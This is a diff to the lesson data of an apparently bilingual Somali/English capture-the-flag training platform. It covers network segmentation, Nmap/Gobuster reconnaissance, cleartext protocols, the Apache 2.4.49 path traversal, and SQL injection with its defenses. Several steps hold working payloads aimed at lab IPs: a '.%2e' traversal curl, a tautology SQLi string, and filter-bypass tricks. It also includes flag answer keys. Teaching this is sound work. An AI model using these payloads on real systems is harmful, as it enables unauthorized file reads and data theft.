@@ -10,31 +10,42 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
         en: 'Network Segmentation & DMZ Architecture',
       },
       summary: {
-        so: 'Baro sida shirkaduhu u kala saaraan mashiinnada dadweynaha u furan (DMZ) iyo kaydka xogta gudaha ee ammaanka ah (Vault).',
-        en: 'Learn how perimeter firewalls separate public-facing DMZ servers from restricted internal databases.',
+        so: 'Baro waxa ay tahay kala-qaybinta shabakadda (Network Segmentation), sababta server-rada dibadda loogu rido aagga DMZ (10.10.2.0/24), iyo sida shirkaduhu uga ilaaliyaan kaydka xogta gudaha (Vault) weerarrada tooska ah.',
+        en: 'Understand what network segmentation is, why internet-facing servers sit inside a DMZ subnet (10.10.2.0/24), and how organizations protect internal databases in real-world enterprise architecture.',
       },
       diagramType: 'network',
       steps: [
         {
           stepNumber: 1,
           title: {
-            so: 'Kala Saarista Aagagga Shabakadda (Subnetting)',
-            en: 'Segmenting Network Zones with Subnets',
+            so: 'Waa maxay Network Segmentation iyo Aagga DMZ?',
+            en: 'What It Is: Subnets, DMZ & Internal Vault Zones',
           },
           body: {
-            so: 'Shirkaduhu waxay geliyaan server-rada dadweynaha u furan aagga DMZ (10.10.2.0/24), halka kaydka xogta muhiimka ah (core-vault-db) lagu qariyo gudaha dambe ee 10.10.8.0/24 si aan si toos ah looga soo gelin internet-ka.',
-            en: 'Organizations isolate public-facing web portals inside a DMZ subnet (10.10.2.0/24) while placing sensitive PostgreSQL databases in an internal Vault subnet (10.10.8.0/24) behind strict firewall rules.',
+            so: 'Kala-qaybinta shabakadda (Network Segmentation) waa habka shabakad weyn loogu kala jebiyo aagag yaryar (Subnets) si qalab kasta aanu si xor ah ula xiriiri karin qalabka kale. Shirkaduhu waxay geliyaan server-rada dadweynaha u furan (sida bogga shirkadda dmz-portal-01 iyo server-ka faylasha legacy-ftp-02) gudaha aagga DMZ (10.10.2.0/24). Dhanka kale, kaydka xogta xasaasiga ah ee core-vault-db (10.10.8.100) waxaa lagu qariyaa aag gudaha ah oo xaddidan (Internal Vault 10.10.8.0/24).',
+            en: 'Network segmentation divides a corporate network into isolated IP subnets so a breach in one zone cannot immediately reach everything else. Public-facing hosts such as dmz-portal-01 and legacy-ftp-02 reside inside the Demilitarized Zone (DMZ, 10.10.2.0/24), while sensitive PostgreSQL records on core-vault-db (10.10.8.100) stay locked inside the Internal Vault subnet (10.10.8.0/24).',
           },
         },
         {
           stepNumber: 2,
           title: {
-            so: 'Doorka Gateway Firewall (edge-fw-01)',
-            en: 'The Perimeter Firewall Gateway',
+            so: 'Sababta ay u Dhacdo Halista & Sida Weeraryahanku u Faa’iidaysto',
+            en: 'Why It Happens: Flat Network Failures & Lateral Movement',
           },
           body: {
-            so: 'Xirmo kasta oo ka timaadda mashiinkaaga Kali Linux (192.168.50.8) waxay marka hore soo martaa edge-fw-01 (10.10.1.1), kaasoo go’aamiya port-yada loo oggol yahay inay gudbaan.',
-            en: 'Every packet traveling from your Kali workstation (192.168.50.8) passes through edge-fw-01 (10.10.1.1), which enforces allow/deny policies across zones.',
+            so: 'Haddii shirkaddu lahayn kala-qaybin (Flat Network), weeraryahan jabsada hal web server oo ku yaalla internet-ka wuxuu isla markiiba si toos ah ula xiriiri karaa kaydka xogta macaamiisha iyo password-yada. Xitaa marka DMZ jiro, haddii xeerarka gateway-ga (edge-fw-01 ee 10.10.1.1) ay noqdaan kuwo dabacsan oo u oggolaada DMZ-ga inuu la hadlo port kasta oo gudaha ah, weeraryahanku wuxuu adeegsadaa "Pivoting" si uu uga gudbo aagga DMZ una galo Vault-ka.',
+            en: 'In a flat network without segmentation, compromising one public web application gives an attacker immediate Layer-3 reachability to payroll databases and domain controllers. Even with a DMZ present, overly permissive rules on edge-fw-01 (10.10.1.1) allow compromised DMZ machines to pivot laterally into the Internal Vault.',
+          },
+        },
+        {
+          stepNumber: 3,
+          title: {
+            so: 'Sida Dhabta ah ee Loo Difaaco (Real-Life Defense)',
+            en: 'How to Defend: Zero-Trust Firewall Policies & Least Privilege',
+          },
+          body: {
+            so: 'Nolosha dhabta ah, injineerada amnigu waxay ku dhaqmaan xeerka "Default Deny" iyagoo adeegsanaya edge-fw-01: DMZ-gu wuxuu kaliya ku xiriiri karaa Internal API-ga iyadoo la marayo hal port oo la oggol yahay (sida 443/TCP ama 5432/TCP oo u gaar ah API-ga), halka mashiinnada dibadda (192.168.50.8) aan marna loo oggolayn inay toos u gaaraan 10.10.8.0/24. Intaa waxaa dheer, xog kasta oo u dhexaysa aagagga waa in lagu dabagalaa SIEM.',
+            en: 'In production, network engineers enforce a strict Default-Deny policy on edge-fw-01: external hosts (192.168.50.8) can only reach explicit DMZ ports (80/443), DMZ hosts may only invoke a narrow internal API port, and direct access from DMZ or Internet to 10.10.8.0/24 is explicitly dropped and logged.',
           },
         },
       ],
@@ -47,8 +58,8 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
           {
             label: { so: 'External Range', en: 'External Range' },
             description: {
-              so: '192.168.50.8 — Mashiinkaaga Kali Linux ee aad ka soo bilaabayso baaritaanka.',
-              en: '192.168.50.8 — Your external Kali operator workstation used for reconnaissance.',
+              so: '192.168.50.8 — Mashiinkaaga Kali Linux ee aad ka soo bilaabayso baaritaanka dibadda.',
+              en: '192.168.50.8 — Your external Kali operator workstation used for authorized reconnaissance.',
             },
           },
           {
@@ -61,8 +72,8 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
           {
             label: { so: 'Internal Vault', en: 'Internal Vault' },
             description: {
-              so: '10.10.8.100 — Kaydka xogta shirkadda oo ka xiran gelitaanka tooska ah ee dibadda.',
-              en: '10.10.8.100 — Restricted core PostgreSQL vault unreachable from external networks.',
+              so: '10.10.8.100 (core-vault-db) — Kaydka xogta shirkadda oo ka xiran gelitaanka tooska ah ee dibadda.',
+              en: '10.10.8.100 (core-vault-db) — Restricted core PostgreSQL vault unreachable from external networks.',
             },
           },
         ],
@@ -106,37 +117,48 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
       taskNumber: 2,
       title: {
         so: 'Sawiridda Port-yada iyo Adeegyada (Nmap & Gobuster)',
-        en: 'Port Discovery & Service Enumeration (Nmap)',
+        en: 'Port Discovery & Service Enumeration (Nmap & Gobuster)',
       },
       summary: {
-        so: 'Adeegso Nmap iyo Gobuster si aad u ogaato port-yada furan, noocyada software-ka, iyo waddooyinka web-ka qarsoon.',
-        en: 'Use Nmap service probing and Gobuster directory brute-forcing to uncover exposed attack surfaces.',
+        so: 'Baro sida Nmap u sawiro port-yada TCP/UDP ee furan, sababta noocyada software-ka duqoobay u keenaan halis CVE, iyo sida Gobuster u helo waddooyinka qarsoon ee web-ka.',
+        en: 'Learn what Nmap port scanning and Gobuster directory enumeration are, why banner exposure leads to CVE discovery, and how defenders reduce their external attack surface.',
       },
       diagramType: 'network',
       steps: [
         {
           stepNumber: 1,
           title: {
-            so: 'Sawiridda Nooca Adeegga (Nmap -sV)',
-            en: 'Service Version Fingerprinting (Nmap -sV)',
+            so: 'Waa maxay Network Scanning & Service Fingerprinting (Nmap -sV)?',
+            en: 'What It Is: Active Port & Service Discovery (Nmap -sV)',
           },
           body: {
-            so: 'Calanka -sV ee Nmap wuxuu soo saaraa nooca dhabta ah ee software-ka shaqeynaya, sida Apache httpd 2.4.49 ama vsftpd 2.3.4, taasoo kuu sahlaysa helitaanka daldaloolada CVE.',
-            en: 'Adding the -sV flag instructs Nmap to interrogate open TCP ports and return exact software banners such as Apache httpd 2.4.49 or vsftpd 2.3.4.',
+            so: 'Network Scanning waa habka lagu ogaado mashiinnada nool iyo adeegyada ka furan shabakadda. Markii aad oroddo amarka "nmap -sV 10.10.2.0/24", Nmap wuxuu xirmooyin TCP SYN ah u diraa port-yada server-ka si uu u arko kuwa furan (Open), kadibna calanka -sV wuxuu akhriyaa jawaabta banner-ka si uu u ogaado nooca saxda ah ee software-ka, sida Apache httpd 2.4.49 ama vsftpd 2.3.4.',
+            en: 'Network scanning maps live hosts and listening TCP/UDP services across a subnet. Running "nmap -sV 10.10.2.0/24" sends SYN probes to identify open ports and then performs service banner grabbing (-sV) to report exact software versions such as Apache httpd 2.4.49 or vsftpd 2.3.4.',
           },
           codeSnippet: 'nmap -sV 10.10.2.0/24',
         },
         {
           stepNumber: 2,
           title: {
-            so: 'Helitaanka Galalka Qarsoon (Gobuster)',
-            en: 'Web Directory Brute-Forcing (Gobuster)',
+            so: 'Sababta ay u Dhacdo: Galalka Qarsoon & Banner Leaks (Gobuster)',
+            en: 'Why It Happens: Hidden Endpoints & Directory Brute-Forcing (Gobuster)',
           },
           body: {
-            so: 'Gobuster wuxuu tijaabiyaa liis ereyo ah si uu u helo bogag qarsoon oo aan ku jirin bogga hore, sida /cgi-bin/ ama /admin.',
-            en: 'Gobuster sends rapid HTTP requests using a wordlist to discover hidden paths like /cgi-bin/ or /backup.',
+            so: 'Maamulayaasha IT-gu waxay mararka qaar ka tagaan galal muhiim ah oo aan link-goodu ku jirin bogga hore (sida /admin-backup ama /cgi-bin/), iyagoo u malaynaya in aan la arki karin ("Security through obscurity"). Qalabka Gobuster wuxuu si degdeg ah u diraa kumanaan codsi HTTP ah isagoo adeegsanaya liis ereyo ah (Wordlist) si uu u helo waddo kasta oo soo celisa Status 200 ama 403.',
+            en: 'Developers frequently leave sensitive endpoints (/cgi-bin/, /admin-backup, /.env) unlinked from the homepage, assuming nobody will guess them ("security through obscurity"). Tools like Gobuster send thousands of automated HTTP requests from a wordlist to uncover hidden paths returning 200 OK, 301 Redirect, or 403 Forbidden.',
           },
           codeSnippet: 'gobuster dir -u http://10.10.2.14',
+        },
+        {
+          stepNumber: 3,
+          title: {
+            so: 'Sida Dhabta ah ee Loo Difaaco (Attack Surface Reduction)',
+            en: 'How to Defend: Minimize Exposure, Rate-Limit & Patch Banners',
+          },
+          body: {
+            so: 'Si looga hortago reconnaissance-ka weeraryahanka: (1) Xir dhammaan port-yada aan loo baahnayn adigoo adeegsanaya Firewall. (2) Ka saar galalka tijaabada iyo backup-yada server-ka web-ka. (3) Xaddid tirada codsiyada (Rate Limiting / WAF) ee hal IP ka iman kara si loo joojiyo Gobuster, isla markaana ku qari nooca software-ka HTTP headers (ServerTokens Prod).',
+            en: 'Defenders shrink the attack surface by: (1) closing unused ports at the firewall so Nmap sees minimal exposure, (2) removing backup archives and legacy /cgi-bin directories from production web roots, (3) deploying WAF rate-limiting against Gobuster floods, and (4) suppressing verbose server version headers (ServerTokens Prod).',
+          },
         },
       ],
       comparisonTable: {
@@ -148,14 +170,14 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
           {
             label: { so: 'nmap -sV', en: 'nmap -sV' },
             description: {
-              so: 'Wuxuu baaraa port-yada furan iyo nooca software-ka si loogu xiro CVE-yada.',
-              en: 'Detects open ports and running service versions for vulnerability matching.',
+              so: 'Wuxuu baaraa port-yada furan iyo nooca software-ka si loogu xiro daldaloolada CVE.',
+              en: 'Detects open ports and running service versions for CVE matching.',
             },
           },
           {
             label: { so: 'gobuster dir', en: 'gobuster dir' },
             description: {
-              so: 'Wuxuu ogaadaa waddooyinka qarsoon ee web-ka (sida /cgi-bin/).',
+              so: 'Wuxuu ogaadaa waddooyinka qarsoon ee web-ka (sida /cgi-bin/ ama /admin-backup).',
               en: 'Enumerates hidden web directories and endpoints on HTTP servers.',
             },
           },
@@ -204,36 +226,47 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
       taskNumber: 3,
       title: {
         so: 'Adeegyada Cleartext (FTP/Telnet) & Path Traversal',
-        en: 'Cleartext Protocols & Apache Path Traversal',
+        en: 'Cleartext Protocols & Apache Path Traversal (CVE-2021-41773)',
       },
       summary: {
-        so: 'Faham sababta FTP/Telnet iyo Apache 2.4.49 ay halis u yihiin iyo sida Blue Team-ku u xiraan.',
-        en: 'Understand why unencrypted FTP/Telnet and unpatched Apache 2.4.49 expose secrets, and how defenders patch them.',
+        so: 'Faham sababta adeegyada sir la’aanta ah (FTP Port 21 & Telnet Port 23) iyo Apache 2.4.49 ay u daadiyaan sirta shirkadda, iyo sida Blue Team-ku u xiraan.',
+        en: 'Understand what cleartext protocols and Apache path traversal are, why they leak sensitive credentials and server files, and how Blue Teams remediate them.',
       },
       diagramType: 'network',
       steps: [
         {
           stepNumber: 1,
           title: {
-            so: 'Halisaha Port 21 (FTP) & Port 23 (Telnet)',
-            en: 'Risks of Port 21 (FTP) and Port 23 (Telnet)',
+            so: 'Waa maxay Adeegyada Cleartext (Port 21 FTP & Port 23 Telnet)?',
+            en: 'What It Is: Unencrypted Cleartext Services (FTP & Telnet)',
           },
           body: {
-            so: 'FTP iyo Telnet waxay xogta iyo password-yada ku diraan qoraal cad (cleartext). Haddii Anonymous FTP uu furan yahay, qof kasta wuu la bixi karaa faylasha kaydka.',
-            en: 'Telnet (Port 23) and FTP (Port 21) transmit credentials in plaintext. Anonymous FTP lets unauthenticated users download staging backups.',
+            so: 'FTP (Port 21) iyo Telnet (Port 23) waa adeegyo qadiimi ah oo xogta iyo password-yada ku dira qoraal cad (Cleartext) iyagoon adeegsan wax encryption ah. Haddii qof ku xiran shabakadda uu dhegeysto xirmooyinka (Packet Sniffing), wuxuu si toos ah u akhriyaa username-ka iyo password-ka. Intaa waxaa dheer, "Anonymous FTP" wuxuu qof kasta u furaa gelitaanka faylasha password la’aan.',
+            en: 'FTP (Port 21) and Telnet (Port 23) are legacy protocols that transmit commands, usernames, passwords, and files in unencrypted plaintext. Any eavesdropper capturing packets on the wire reads credentials directly. Worse, Anonymous FTP allows unauthenticated users to download internal staging archives.',
           },
         },
         {
           stepNumber: 2,
           title: {
-            so: 'Daldaloolka Apache 2.4.49 (CVE-2021-41773)',
-            en: 'Apache 2.4.49 Path Traversal (CVE-2021-41773)',
+            so: 'Sababta & Sida Weerarku u Dhaco: Apache Path Traversal (CVE-2021-41773)',
+            en: 'Why It Happens: Path Normalization Bug in Apache 2.4.49',
           },
           body: {
-            so: 'Apache 2.4.49 wuxuu oggolaadaa in .%2e looga baxo galka web-ka loona akhriyo faylasha server-ka sida /etc/app/flag.txt. Fur Lab-ka oo tijaabi curl!',
-            en: 'Apache 2.4.49 fails to normalize URL-encoded dots (.%2e), letting attackers read files outside the web root like /etc/app/flag.txt.',
+            so: 'Apache HTTP Server 2.4.49 wuxuu lahaa cilad xagga hubinta waddooyinka faylasha ah (Path Normalization). Haddii weeraryahan u diro codsi URL ah oo adeegsanaya xarafka qarsoon ee ".%2e" (oo u dhigma ".."), server-ku wuxuu ku guuldarraystaa inuu xaddido galka web-ka (/var/www/html), taasoo u oggolaanaysa in la akhriyo faylasha sirta ah ee nidaamka sida /etc/app/flag.txt.',
+            en: 'Apache httpd 2.4.49 introduced a path normalization flaw (CVE-2021-41773). When an attacker encodes directory traversal dots as ".%2e" inside a /cgi-bin/ request, Apache decodes the sequence after its security check, letting the attacker escape the web root and read arbitrary files like /etc/app/flag.txt.',
           },
           codeSnippet: 'curl http://10.10.2.14/cgi-bin/.%2e/etc/app/flag.txt',
+        },
+        {
+          stepNumber: 3,
+          title: {
+            so: 'Sida Dhabta ah ee Loo Difaaco: Hardening & Patch Management',
+            en: 'How to Defend: Replace Cleartext Protocols & Patch Promptly',
+          },
+          body: {
+            so: 'Difaaca dhabta ahi wuxuu leeyahay laba tallaabo oo khasab ah: (1) Xir Port 21 iyo Port 23 isla markiiba, kuna beddel SSH (Port 22 oo adeegsada Public Key Auth) iyo SFTP si xog kasta loo siro. (2) Ku hay barnaamijyada server-ka kuwo cusub adigoo u cusbooneysiinaya Apache nuqulka 2.4.62 (ama wixii ka dambeeya 2.4.51) una shidayaa xeerarka ogolaanshaha galka ee adag.',
+            en: 'Real-world remediation requires: (1) immediately disabling Telnet (23) and plain/anonymous FTP (21), replacing them with key-authenticated SSH (22) and SFTP; and (2) maintaining an active vulnerability patching cadence—upgrading Apache 2.4.49 to patched 2.4.62+ and restricting directory traversal permissions.',
+          },
         },
       ],
       comparisonTable: {
@@ -245,15 +278,15 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
           {
             label: { so: '21/TCP · FTP', en: '21/TCP · FTP' },
             description: {
-              so: 'Gelitaan Anonymous ah & sir la’aan — ku xir amarka close-port.',
-              en: 'Plaintext & anonymous access — disable and replace with SFTP.',
+              so: 'Gelitaan Anonymous ah & sir la’aan — ku xir amarka close-port una beddel SFTP.',
+              en: 'Plaintext & anonymous access — disable Port 21 and migrate to SFTP.',
             },
           },
           {
             label: { so: '23/TCP · Telnet', en: '23/TCP · Telnet' },
             description: {
-              so: 'Sir ma laha; password-ku wuu muuqdaa — u beddel SSH (Port 22).',
-              en: 'Unencrypted shell — close Port 23 and enforce key-based SSH.',
+              so: 'Sir ma laha; password-ku wuu muuqdaa — xir Port 23 oo adeegso SSH (Port 22).',
+              en: 'Unencrypted remote shell — close Port 23 and enforce key-based SSH.',
             },
           },
           {
@@ -287,25 +320,48 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
       taskNumber: 4,
       title: {
         so: 'Layliga Terminal-ka & Gudbinta Calanka',
-        en: 'Terminal Exploitation & Flag Capture',
+        en: 'Terminal Exploitation, Hardening & Flag Capture',
       },
       summary: {
-        so: 'Guji badhanka "Fur Lab-ka" (Open Lab) ee midigta sare, ku orod amarada terminal-ka Kali Linux, hel calanka GAASHAAN{...}, kadibna hoos ku hubi.',
-        en: 'Click Open Lab in the top-right, run commands inside the Kali Linux terminal to uncover the hidden flag, harden legacy ports, and verify the flag below.',
+        so: 'Isticmaal terminal-ka dhinaca midig ku yaalla si aad u baarto shabakadda DMZ, u soo saarto calanka GAASHAAN{...}, kadibna u adkayso mashiinnada jilicsan.',
+        en: 'Use the dark interactive Kali Linux terminal on the right to enumerate the DMZ subnet, extract the GAASHAAN{...} flag, harden vulnerable services, and verify below.',
       },
       diagramType: 'network',
       steps: [
         {
           stepNumber: 1,
           title: {
-            so: 'Fur Lab-ka oo Orod Amarada Reconnaissance',
-            en: 'Open the Lab Terminal and Capture the Flag',
+            so: 'Baaritaanka Gudaha & Helitaanka Calanka (Red Team)',
+            en: 'Step 1 — Enumerate Local Files & DMZ Hosts',
           },
           body: {
-            so: 'Ku qor terminal-ka: "ls", "cat flag.txt", "nmap -sV 10.10.2.0/24", ama ku baar server-ka DMZ adigoo adeegsanaya curl/ftp. Kadib xir port-yada 21/23 oo hagaaji Apache.',
-            en: 'Run "ls", "cat flag.txt", and "nmap -sV 10.10.2.0/24" inside the terminal, or exploit 10.10.2.14 via curl. Then harden ports 21/23 and patch Apache.',
+            so: 'Ku qor terminal-ka midig: "ls" iyo "cat flag.txt" si aad u akhrido faylka maxalliga ah, ama ku orod "nmap -sV 10.10.2.0/24" iyo "gobuster dir -u http://10.10.2.14" si aad u ogaato daldaloolada DMZ.',
+            en: 'Inside the Kali terminal on the right, run "ls" and "cat flag.txt" to inspect local files, then execute "nmap -sV 10.10.2.0/24" and "gobuster dir -u http://10.10.2.14" to map exposed DMZ services.',
           },
           codeSnippet: 'ls && cat flag.txt',
+        },
+        {
+          stepNumber: 2,
+          title: {
+            so: 'Tijaabinta Path Traversal & FTP (Verification)',
+            en: 'Step 2 — Verify Path Traversal & Anonymous FTP',
+          },
+          body: {
+            so: 'Tijaabi in daldaloolku dhab yahay adigoo adeegsanaya "curl http://10.10.2.14/cgi-bin/.%2e/etc/app/flag.txt" ama ku xir "ftp 10.10.2.19" si aad u aragto xogta ku jirta.',
+            en: 'Confirm exploitability using "curl http://10.10.2.14/cgi-bin/.%2e/etc/app/flag.txt" or inspect exposed staging backups via "ftp 10.10.2.19".',
+          },
+          codeSnippet: 'curl http://10.10.2.14/cgi-bin/.%2e/etc/app/flag.txt',
+        },
+        {
+          stepNumber: 3,
+          title: {
+            so: 'Adkaynta Nidaamka (Blue Team Remediation)',
+            en: 'Step 3 — Close Legacy Ports & Patch Apache',
+          },
+          body: {
+            so: 'Marka aad hesho calanka, guji mashiinka legacy-ftp-02 ee khariidadda si aad u xirto Port 21 iyo Port 23, kadibna guji dmz-portal-01 oo dhagsii "Upgrade Apache 2.4.62" si aad u dhammaystirto difaaca.',
+            en: 'After extracting the flag, select legacy-ftp-02 on the topology map to close Ports 21 & 23, then select dmz-portal-01 and apply the Apache 2.4.62 security patch.',
+          },
         },
       ],
       questions: [
@@ -325,8 +381,8 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
             'GAASHAAN{ftp_4n0nym0us_l34k_x92}',
           ],
           hint: {
-            so: 'Fur Lab-ka kadibna ku qor "cat flag.txt" terminal-ka dhexdiisa.',
-            en: 'Open the Lab and run "cat flag.txt" in the Kali Linux terminal.',
+            so: 'Ku qor "cat flag.txt" terminal-ka midig ku yaalla dhexdiisa.',
+            en: 'Run "cat flag.txt" inside the Kali Linux terminal on the right.',
           },
           xpReward: 100,
           isFlagQuestion: true,
@@ -345,32 +401,43 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
         en: 'Understanding SQL Injection & String Concatenation',
       },
       summary: {
-        so: 'Baro sida xogta isticmaalaha ee aan la sifayn ay u beddesho amarka SQL una daabacdo xogta sirta ah.',
-        en: 'Discover how unescaped single quotes break out of SQL string literals and alter query logic.',
+        so: 'Baro waxa uu yahay SQL Injection (SQLi), sababta isku-darka qoraalka (String Concatenation) uu u keeno in amarka database-ka la afduubo, iyo sida weeraryahanku u soo saaro xogta sirta ah.',
+        en: 'Learn what SQL Injection is, why unsafe string concatenation lets user input rewrite SQL queries, and how attackers bypass authentication and dump sensitive database tables.',
       },
       diagramType: 'sqli',
       steps: [
         {
           stepNumber: 1,
           title: {
-            so: 'Isku-darka Qoraalka (Unsafe String Concatenation)',
-            en: 'Unsafe String Concatenation in Queries',
+            so: 'Waa maxay SQL Injection (SQLi)?',
+            en: 'What It Is: Code Injection Against Database Queries',
           },
           body: {
-            so: 'Marka backend-ku si toos ah ugu daro waxa isticmaaluhu qoray gudaha SQL query-ga, calaamadda (\') waxay xirtaa qoraalka hore waxayna furtaa amar cusub.',
-            en: 'When backend code builds SQL via string concatenation, a single quote (\') closes the username literal and injects arbitrary SQL predicates.',
+            so: 'SQL Injection waa daldalool amni oo web-ka ku dhaca marka xogta uu soo geliyo isticmaaluhu ay si toos ah u beddesho qaab-dhismeedka amarka SQL ee database-ka loo dirayo. Halkii magaca shaqaalaha loo akhrin lahaa qoraal raadin caadi ah, database-ku wuxuu u fahmaa inuu yahay amar cusub oo u fasaxaya soo saaridda xogta shirkadda.',
+            en: 'SQL Injection occurs when untrusted user input is interpreted as executable SQL commands rather than harmless literal data. Instead of searching for a single username, the database executes injected SQL operators that reveal restricted columns or bypass login checks.',
           },
-          codeSnippet: "SELECT * FROM employees WHERE username = '' OR '1'='1';",
         },
         {
           stepNumber: 2,
           title: {
-            so: 'Xaaladda Runta Mar Walba (Tautology)',
-            en: 'The Always-True Tautology Bypass',
+            so: 'Sababta & Sida uu u Dhaco: String Concatenation & Tautology',
+            en: 'Why It Happens: Single-Quote Breakout & Always-True Logic',
           },
           body: {
-            so: 'Maadaama \'1\'=\'1\' ay mar walba run (TRUE) tahay, WHERE clause-ku wuxuu qabanayaa dhammaan shaqaalaha wuxuuna soo bandhigayaa tiirka secret_note.',
-            en: 'Because \'1\'=\'1\' always evaluates to TRUE, the database returns every employee record and leaks confidential secret_note fields.',
+            so: 'Dhibaatadu waxay timaaddaa marka developer-ku ku dhiso amarka SQL isku-darka qoraalka sida: "WHERE username = \'" + input + "\'". Haddii weeraryahanku qoro \' OR \'1\'=\'1, calaamadda hore (\') waxay xirtaa qoraalkii hore, OR \'1\'=\'1\' waxay noqotaa xaalad mar walba RUN ah (TRUE), database-kuna wuxuu soo daabacaa dhammaan shaqaalaha iyo sirta ku qoran.',
+            en: 'The root cause is building SQL strings via concatenation ("WHERE username = \'" + input + "\'"). Typing \' OR \'1\'=\'1 closes the string literal with the single quote (\') and appends a boolean tautology (\'1\'=\'1\' is always TRUE), forcing the WHERE clause to match and dump every row in the employees table.',
+          },
+          codeSnippet: "SELECT * FROM employees WHERE username = '' OR '1'='1';",
+        },
+        {
+          stepNumber: 3,
+          title: {
+            so: 'Sida Dhabta ah ee Loo Difaaco: Input Validation & Least Privilege',
+            en: 'How to Defend: Query Binding & Database Account Isolation',
+          },
+          body: {
+            so: 'Nolosha dhabta ah, difaaca koowaad waa joojinta String Concatenation iyo isticmaalka Parameterized Queries (Prepared Statements). Waxaa intaa dheer: (1) Adeegso Database User leh awood xaddidan (Least Privilege — tusaale web app-ku yaanuu lahayn DROP TABLE ama ADMIN). (2) Xaddid tiirarka la soo celinayo (yaan la qorin SELECT *). (3) Ku dar Web Application Firewall (WAF) si loo ogaado isku-dayada SQLi.',
+            en: 'In production engineering: (1) replace all concatenated queries with Parameterized Queries, (2) enforce Least Privilege on database accounts so the web tier cannot read system tables or drop schemas, (3) avoid wildcard "SELECT *" projections that leak secret columns, and (4) log anomalous SQL errors in your SIEM without exposing stack traces to users.',
           },
         },
       ],
@@ -413,8 +480,8 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
           placeholder: { so: '______ _____', en: '______ _____' },
           acceptedAnswers: ["'", 'single quote', 'quote'],
           hint: {
-            so: 'Fiiri Tallaabada 1: calaamadda ( \' ) waxaa loo yaqaan single quote.',
-            en: 'Check Step 1: it is called a single quote (\').',
+            so: 'Fiiri Tallaabada 2: calaamadda ( \' ) waxaa loo yaqaan single quote.',
+            en: 'Check Step 2: it is called a single quote (\').',
           },
           xpReward: 15,
         },
@@ -428,22 +495,44 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
         en: 'Defending Against SQLi with Parameterized Queries',
       },
       summary: {
-        so: 'Arag sababta Prepared Statements ($1) ay u joojiyaan dhammaan weerarrada SQL Injection.',
-        en: 'Learn why separating SQL templates from bound parameters neutralizes injection payloads completely.',
+        so: 'Faham qaabka shaqo ee Parameterized Queries (Prepared Statements), sababta ay u kala saaraan amarka SQL iyo xogta, iyo sida ORM-yada casriga ahi u joojiyaan SQLi.',
+        en: 'Understand how Parameterized Queries (Prepared Statements) work inside the database engine, why blacklists fail, and how proper binding completely neutralizes SQL Injection.',
       },
       diagramType: 'sqli',
       steps: [
         {
           stepNumber: 1,
           title: {
-            so: 'Kala Saarista Koodka & Xogta ($1)',
-            en: 'Separating Code Structure from User Data ($1)',
+            so: 'Waa maxay Parameterized Query ($1)?',
+            en: 'What It Is: Separating SQL Code from Bound Values ($1)',
           },
           body: {
-            so: 'Marka la isticmaalo Parameterized Query, database-ku wuxuu marka hore diyaariyaa qaabka amarka, kadibna waxa isticmaaluhu qoray wuxuu u qaataa qoraal caadi ah ($1).',
-            en: 'With parameterized queries, the database compiles the SQL AST first and binds user input strictly as a literal string parameter ($1).',
+            so: 'Parameterized Query (oo sidoo kale loo yaqaan Prepared Statement) waa hab ammaan ah oo database-ka loogu diro qaabka amarka SQL oo leh meel banaan ($1 ama ?), iyadoo xogta isticmaalaha loo diro gaar ahaan. Database-ku marka hore wuu diyaariyaa qaabka amarka, kadibna wuxuu $1 u akhriyaa sidii qoraal caadi ah oo keliya.',
+            en: 'A Parameterized Query sends the SQL command template containing placeholders ($1 or ?) separately from the user-supplied value. The database engine compiles the query execution plan first, then safely inserts the bound parameter strictly as a data value—never as executable syntax.',
           },
           codeSnippet: 'db.query("SELECT * FROM employees WHERE username = $1", [input]);',
+        },
+        {
+          stepNumber: 2,
+          title: {
+            so: 'Sababta ay Filtering-ka Gacanta ah u Fashilmaan',
+            en: 'Why It Happens: Why Naive Input Blacklists Fail',
+          },
+          body: {
+            so: 'Barnaamij-sameeyayaasha qaar waxay isku dayaan inay tirtiraan ereyada "OR" ama "--" iyagoo adeegsanaya regex. Hase yeeshee, weeraryahannadu si fudud ayay uga gudbaan (sida oR, /**/, ama hex encoding), halka haddii la beddelo qoraalka magac caadi ah (sida O\'Brien) uu jabo. Sababtaas darteed, kala-saarista xogta iyo koodka ($1) waa xalka keliya ee boqolkiiba boqol sugan.',
+            en: 'Developers sometimes attempt regex blacklists to strip keywords like "OR" or "--". Attackers routinely bypass filters via case variation (oR), inline SQL comments (/**/), or alternative encodings, while legitimate names like "O\'Brien" break. Structural separation via placeholders ($1) eliminates the entire vulnerability class.',
+          },
+        },
+        {
+          stepNumber: 3,
+          title: {
+            so: 'Sida Dhabta ah ee Loo Difaaco: ORM & Static Code Analysis',
+            en: 'How to Defend: Use Parameterized Drivers & CI/CD SAST Checks',
+          },
+          body: {
+            so: 'Nolosha dhabta ah, marka aad dhisayso Node.js, Python, ama Go backend: (1) Mar walba u gudbi xogta qaab parameter array ah [userInput] ama adeegso ORM sugan sida Drizzle/Prisma. (2) Ku dar qalabka SAST (sida ESLint security rules ama Semgrep) gudaha GitHub Actions si loo diido kood kasta oo isku dara template strings gudaha db.query().',
+            en: 'In real software teams: (1) always pass user values as parameter arrays ([userInput]) or use type-safe ORMs like Drizzle/Prisma without raw interpolation, and (2) enable automated SAST scanners (Semgrep, CodeQL) in CI/CD pipelines to block unsafe template literals inside database calls before deployment.',
+          },
         },
       ],
       comparisonTable: {
@@ -455,14 +544,14 @@ export const ROOM_LESSONS: Record<RoomId, RoomTask[]> = {
           {
             label: { so: 'String Concatenation', en: 'String Concatenation' },
             description: {
-              so: 'HALIS: Xogta isticmaaluhu waxay noqon kartaa amar SQL ah.',
+              so: 'HALIS: Xogta isticmaaluhu waxay beddeli kartaa amarka SQL.',
               en: 'VULNERABLE: User input can alter SQL execution logic.',
             },
           },
           {
             label: { so: 'Parameterized ($1)', en: 'Parameterized ($1)' },
             description: {
